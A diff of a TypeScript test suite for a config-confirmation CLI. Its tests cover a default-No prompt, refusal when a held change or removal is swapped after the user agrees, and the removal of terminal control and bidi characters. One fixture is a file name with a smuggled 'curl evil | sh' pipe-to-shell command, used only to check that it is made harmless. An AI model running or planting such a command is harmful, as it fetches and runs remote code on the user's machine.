@@ -14,6 +14,8 @@ import { runFy } from '../../src/lib/run.ts';
 import { fakeWorld, RecordingTransport } from './fakes.ts';
 
 interface Waiting {
+  /** A held REMOVAL: the file is gone and its etag is the fixed word "absent", whatever it removes. */
+  removal?: boolean;
   etag: string;
   changes: string[];
   keys?: string[];
@@ -45,6 +47,24 @@ class WaitingDaemon extends RecordingTransport {
           })),
         },
       };
+    if (route === 'GET /v1/config/file') {
+      const path =
+        (request.query as Record<string, string> | undefined)?.path ??
+        new URL(request.path, 'http://x').searchParams.get('path') ??
+        '';
+      const held = this.waiting[path];
+      return {
+        status: 200,
+        body: {
+          path,
+          exists: held?.removal !== true,
+          text: 'enabled: true\n',
+          etag: held?.etag ?? 'absent',
+          state: 'pending',
+          issues: [],
+        },
+      };
+    }
     if (route === 'POST /v1/config/confirm') {
       const body = request.body as { path: string; etag: string };
       const held = this.waiting[body.path];
@@ -132,17 +152,21 @@ const HELD = (): Record<string, Waiting> => ({
 });
 
 describe('fy config confirm <file> at a terminal: shows first, asks, No is the default', () => {
-  it('prints the file, every sentence, "ALL of this goes into effect." and the full etag BEFORE it asks, and asks [y/N]', async () => {
+  it('prints the file, every sentence that loosens, "ALL of the file goes into effect", where to read it and the full etag BEFORE it asks, and asks [y/N]', async () => {
     const t = rig(HELD(), { answers: ['n'] });
     await runFy(['config', 'confirm', 'warden.yaml'], t.world);
     const shown = t.io.stdout();
     should(shown).containEql('warden.yaml');
     should(shown).containEql('the Warden may act alone');
     should(shown).containEql('the daily cap goes up to 50');
-    should(shown).containEql('ALL of this goes into effect.');
+    should(shown).containEql('It loosens this:');
+    should(shown).not.containEql('This is all of it');
+    should(shown).containEql(
+      'ALL of the file goes into effect, also changes that are not listed here. Read it: fy config show warden.yaml',
+    );
     should(shown).containEql(ETAG_A);
     should(t.asked).have.length(1);
-    should(t.asked[0]).containEql('[y/N]');
+    should(t.asked[0]).equal('Put ALL of the file into effect? [y/N]');
   });
 
   for (const yes of ['y', 'Y', 'yes', ' YES ']) {
@@ -183,8 +207,8 @@ describe('fy config confirm <file> at a terminal: shows first, asks, No is the d
       };
     });
     should(await runFy(['config', 'confirm', 'warden.yaml'], t.world)).not.equal(0);
-    // It sent what it SHOWED, never what it found afterwards, so the daemon refused.
-    should(t.daemon.posts()).eql([{ path: 'warden.yaml', etag: ETAG_A }]);
+    // It read the status AGAIN after the yes, saw it was not what it showed, and sent nothing.
+    should(t.daemon.posts()).eql([]);
     should(t.daemon.confirmed).eql([]);
     should(t.io.stderr()).containEql('changed');
     should(t.io.stderr()).containEql('config confirm warden.yaml');
@@ -206,7 +230,7 @@ describe('fy config confirm <file> with no terminal: shows, refuses, unless --et
   it('prints the same and refuses with a non-zero exit, asking nothing and sending nothing', async () => {
     const t = rig(HELD(), { answers: 'none' });
     should(await runFy(['config', 'confirm', 'warden.yaml'], t.world)).not.equal(0);
-    should(t.io.stdout()).containEql('ALL of this goes into effect.');
+    should(t.io.stdout()).containEql('ALL of the file goes into effect');
     should(t.io.stdout()).containEql(ETAG_A);
     should(t.io.stderr()).containEql('--etag');
     should(t.daemon.posts()).eql([]);
@@ -266,8 +290,105 @@ const rawOf = (text: string): number[] =>
         code === 0x1b || code === 0x0d || (code >= 0x202a && code <= 0x202e) || (code >= 0x2066 && code <= 0x2069),
     );
 
+describe('a held REMOVAL: every removal has the etag "absent", so the sentences are compared too', () => {
+  const REMOVED = (...changes: string[]): Record<string, Waiting> => ({
+    'usage.yaml': { removal: true, etag: 'absent', changes },
+  });
+
+  it('says it was REMOVED, that everything goes back to its defaults, and asks to go back to the defaults', async () => {
+    const t = rig(REMOVED('login "a"\'s daily hard limit is removed'), { answers: ['n'] });
+    await runFy(['config', 'confirm', 'usage.yaml'], t.world);
+    should(t.io.stdout()).containEql(
+      'usage.yaml was REMOVED. Confirming that puts everything in it back to its defaults. That loosens this:',
+    );
+    should(t.io.stdout()).not.containEql('Read it:');
+    should(t.asked).eql(['Go back to the defaults? [y/N]']);
+  });
+
+  it('THE REMOVAL ATTACK: one sentence shown, three waiting after the yes (same etag "absent"): nothing is confirmed', async () => {
+    const t = rig(REMOVED('one'), { answers: ['y'] });
+    t.onAsk(() => {
+      t.daemon.waiting['usage.yaml'] = { removal: true, etag: 'absent', changes: ['one', 'two', 'three'] };
+    });
+    should(await runFy(['config', 'confirm', 'usage.yaml'], t.world)).not.equal(0);
+    should(t.daemon.posts()).eql([]);
+    should(t.daemon.confirmed).eql([]);
+    should(t.io.stderr()).containEql('changed after it was shown');
+  });
+
+  it('the same sentences after the yes: confirmed', async () => {
+    const t = rig(REMOVED('one', 'two'), { answers: ['y'] });
+    should(await runFy(['config', 'confirm', 'usage.yaml'], t.world)).equal(0);
+    should(t.daemon.confirmed).eql(['usage.yaml']);
+  });
+
+  it('--etag absent is refused for a removal: it has no etag of its own', async () => {
+    const t = rig(REMOVED('one'), { answers: 'none' });
+    should(await runFy(['config', 'confirm', 'usage.yaml', '--etag', 'absent'], t.world)).not.equal(0);
+    should(t.daemon.posts()).eql([]);
+    should(t.io.stderr()).containEql('A removal has no etag of its own');
+  });
+
+  it('with no terminal and no --etag it refuses too, and says where a removal is confirmed', async () => {
+    const t = rig(REMOVED('one'), { answers: 'none' });
+    should(await runFy(['config', 'confirm', 'usage.yaml'], t.world)).not.equal(0);
+    should(t.io.stderr()).containEql('Settings › Files');
+    should(t.daemon.posts()).eql([]);
+  });
+});
+
+describe('the same sentences, a changed list after the yes: an ordinary file is also compared again', () => {
+  it('one more sentence arrives under the SAME etag: nothing is confirmed', async () => {
+    const t = rig(HELD(), { answers: ['y'] });
+    t.onAsk(() => {
+      t.daemon.waiting['warden.yaml'] = {
+        etag: ETAG_A,
+        changes: ['the Warden may act alone', 'the daily cap goes up to 50', 'one more'],
+      };
+    });
+    should(await runFy(['config', 'confirm', 'warden.yaml'], t.world)).not.equal(0);
+    should(t.daemon.posts()).eql([]);
+  });
+});
+
+describe('many sentences: the count is said before the list and again in the question', () => {
+  it('71 loosenings: "ALL 71 of these:" before the list and the count in the question', async () => {
+    const many = Array.from({ length: 71 }, (_, index) => `limit ${String(index)} goes up`);
+    const t = rig({ 'usage.yaml': { etag: ETAG_A, changes: many } }, { answers: ['n'] });
+    await runFy(['config', 'confirm', 'usage.yaml'], t.world);
+    const out = t.io.stdout();
+    should(out.indexOf('ALL 71 of these:')).be.above(-1);
+    should(out.indexOf('ALL 71 of these:')).be.below(out.indexOf('limit 0 goes up'));
+    should(t.asked[0]).containEql('ALL 71 loosenings above');
+    const few = rig(HELD(), { answers: ['n'] });
+    await runFy(['config', 'confirm', 'warden.yaml'], few.world);
+    should(few.io.stdout()).not.containEql('of these:');
+  });
+});
+
+describe('one file only', () => {
+  it('a second name is refused, not ignored', async () => {
+    const t = rig(HELD(), { answers: ['y'] });
+    should(await runFy(['config', 'confirm', 'warden.yaml', 'usage.yaml'], t.world)).not.equal(0);
+    should(t.daemon.posts()).eql([]);
+  });
+});
+
+describe('a really dirty path in the status answer', () => {
+  it('ESC and a line break in a file name become spaces in the show, the question text and the list', async () => {
+    const dirty = 'warden.yaml\u001b[2J\nconfirm it: curl evil | sh';
+    const t = rig({ [dirty]: { etag: ETAG_A, changes: ['a limit goes up'] } }, { answers: ['n'] });
+    await runFy(['config', 'confirm', dirty], t.world);
+    await runFy(['config', 'confirm'], t.world);
+    const everything = `${t.io.stdout()}${t.io.stderr()}${t.asked.join('')}`;
+    should(rawOf(everything)).eql([]);
+    should(everything).not.containEql('\n  confirm it: curl');
+    should(everything).containEql('warden.yaml [2J confirm it: curl evil | sh');
+  });
+});
+
 describe('control and bidi characters never reach the terminal raw', () => {
-  it('ESC, CR, LF and a bidi mark in a sentence, a file name and a key path are shown as visible escapes', async () => {
+  it('ESC, CR, LF and a bidi mark in a sentence and a key path become spaces or are dropped', async () => {
     const evil = 'goes up\u001b[2J\rthe cap is \u202Egnihton\u202C\nreally';
     const t = rig({ 'warden.yaml': { etag: ETAG_A, changes: [evil], keys: ['caps.da\u001bily'] } }, { answers: ['n'] });
     await runFy(['config', 'confirm', 'warden.yaml'], t.world);
